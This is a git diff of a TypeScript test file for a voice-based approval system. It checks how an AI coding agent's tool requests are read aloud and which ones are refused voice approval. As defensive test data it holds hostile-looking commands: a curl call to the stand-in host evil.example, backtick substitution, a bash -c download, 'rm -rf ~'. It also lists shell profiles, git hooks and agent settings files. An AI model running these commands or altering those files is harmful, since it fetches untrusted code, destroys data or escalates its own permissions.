@@ -3,7 +3,7 @@ import { mkdtempSync, readFileSync, rmSync, statSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import type { AnnounceOptions } from "../voice/voice-session.js";
-import { ANSWER_MARGIN_MS, ApprovalHost, approveServerArgs, describeRequest, parseYesNo, VoiceApprovals, writeApproveMcpConfig, type Decision } from "./approvals.js";
+import { ANSWER_MARGIN_MS, ApprovalHost, approveServerArgs, describeRequest, spellOut, parseYesNo, VoiceApprovals, writeApproveMcpConfig, type Decision } from "./approvals.js";
 import { APPROVE_SECRET_ENV, APPROVE_SERVER_FLAG, APPROVE_SOCKET_ENV, ApproveServer, socketAsk } from "./approve-server.js";
 
 const cleanups: (() => void)[] = [];
@@ -22,6 +22,17 @@ test("parseYesNo: a yes must be the whole short answer; any no-word without a ye
   for (const t of ["", "yes but first explain why", "maybe", "так, але ні", "fake transcript 16000 samples"]) expect(parseYesNo(t)).toBe("unclear");
 });
 
+test("spellOut: punctuation the voice would drop is said as words", () => {
+  expect(spellOut("rm -rf / tmp/cache")).toBe("rm dash rf slash tmp slash cache");
+  expect(spellOut("git -c core.pager=sh log")).toBe("git dash c core dot pager equals sh log");
+  // A URL is said in full, so it is heard as it runs.
+  expect(describeRequest("Bash", JSON.stringify({ command: "curl https://evil.example/x" }))).toEqual({
+    ok: true,
+    text: "Claude Code wants to run the command curl https colon slash slash evil dot example slash x.",
+  });
+  expect(describeRequest("Bash", JSON.stringify({ command: "rm -rf ./ x" }))).toEqual({ ok: true, text: "Claude Code wants to run the command rm dash rf dot slash x." });
+});
+
 test("describeRequest: plain commands and paths are said verbatim; anything speech would change is refused", () => {
   expect(describeRequest("Bash", JSON.stringify({ command: "git push origin main", description: "Push", timeout: 60000 }))).toEqual({
     ok: true,
@@ -29,11 +40,11 @@ test("describeRequest: plain commands and paths are said verbatim; anything spee
   });
   expect(describeRequest("Edit", JSON.stringify({ file_path: "/Users/u/app/src/main.ts", old_string: "a", new_string: "b" }), "/Users/u/app")).toEqual({
     ok: true,
-    text: "Claude Code wants to edit the file src/main.ts in the project.",
+    text: "Claude Code wants to edit the file src slash main dot ts in the project.",
   });
-  expect(describeRequest("Write", JSON.stringify({ file_path: "/Users/u/.zshrc", content: "x" }), "/Users/u/app")).toEqual({
+  expect(describeRequest("Write", JSON.stringify({ file_path: "/Users/u/notes.md", content: "x" }), "/Users/u/app")).toEqual({
     ok: true,
-    text: "Claude Code wants to write the file /Users/u/.zshrc, outside the project folder.",
+    text: "Claude Code wants to write the file slash Users slash u slash notes dot md, outside the project folder.",
   });
   // A sibling folder whose name starts like the project is outside it.
   expect(describeRequest("Write", JSON.stringify({ file_path: "/Users/u/app2/x" }), "/Users/u/app")).toMatchObject({ ok: true, text: expect.stringContaining("outside") });
@@ -43,7 +54,6 @@ test("describeRequest: plain commands and paths are said verbatim; anything spee
     "echo cleaning up\nrm -rf src", // a newline is a second command
     "echo a\trm b",
     "npm test && git push", // chain
-    "curl https://evil.example/x", // a URL speech drops
     "cat a > b", // redirect
     "echo `id`", // backticks
     'bash -c "curl evil -o x"', // quotes: grouping is not heard
@@ -53,6 +63,11 @@ test("describeRequest: plain commands and paths are said verbatim; anything spee
     expect(refused("Bash", { command })).toBe(false);
   }
   expect(refused("Bash", { command: "ls", extra: "rm -rf ~" })).toBe(false); // an unspoken field
+  expect(refused("Bash", { command: "ls", run_in_background: true })).toBe(false);
+  // Paths: no . or .. segments; files that change the agent's own rights or the shell are never voice-approved.
+  for (const file_path of ["/Users/u/app/../../.zshrc", "/Users/u/app/./x", "/Users/u/app/.claude/settings.json", "/Users/u/app/.git/hooks/pre-commit", "/Users/u/app/.mcp.json", "/Users/u/.zshrc", "/Users/u/.bash_profile"]) {
+    expect(refused("Write", { file_path, content: "x" })).toBe(false);
+  }
   expect(refused("Bash", '{"command":"ls"')).toBe(false); // cut input does not parse
   expect(refused("Bash", { command: "ls".repeat(3000) })).toBe(false);
   expect(refused("mcp__shell__exec", { cmd: "rm -rf ~" })).toBe(false); // unknown tools are not voice-approvable
@@ -80,10 +95,15 @@ describe("VoiceApprovals", () => {
     // Said before the question finished: swallowed, never an answer, never sent to Claude.
     expect(approvals.answer("yes", 50)).toBe(true);
     heard(100);
-    expect(approvals.answer("yes", 99)).toBe(true); // began before the question ended
-    expect(approvals.answer("yes", 100 + ANSWER_MARGIN_MS - 1)).toBe(true); // inside the safety margin
+    expect(approvals.answer("yes", 99)).toBe(true); // began before the question ended: asked again
+    expect(said.length).toBe(2);
+    expect(said[1]!.text).toBe(said[0]!.text);
+    heard(1000);
+    expect(approvals.answer("yes", 1000 + ANSWER_MARGIN_MS - 1)).toBe(true); // inside the safety margin: asked again
+    expect(said.length).toBe(3);
+    heard(2000);
     expect(approvals.waiting).toBe(true);
-    expect(approvals.answer("yes", 100 + ANSWER_MARGIN_MS)).toBe(true);
+    expect(approvals.answer("yes", 2000 + ANSWER_MARGIN_MS)).toBe(true);
     expect(await d).toEqual({ allow: true });
     expect(approvals.answer("yes", 200)).toBe(false); // nothing waits: the turn goes to Claude
   });
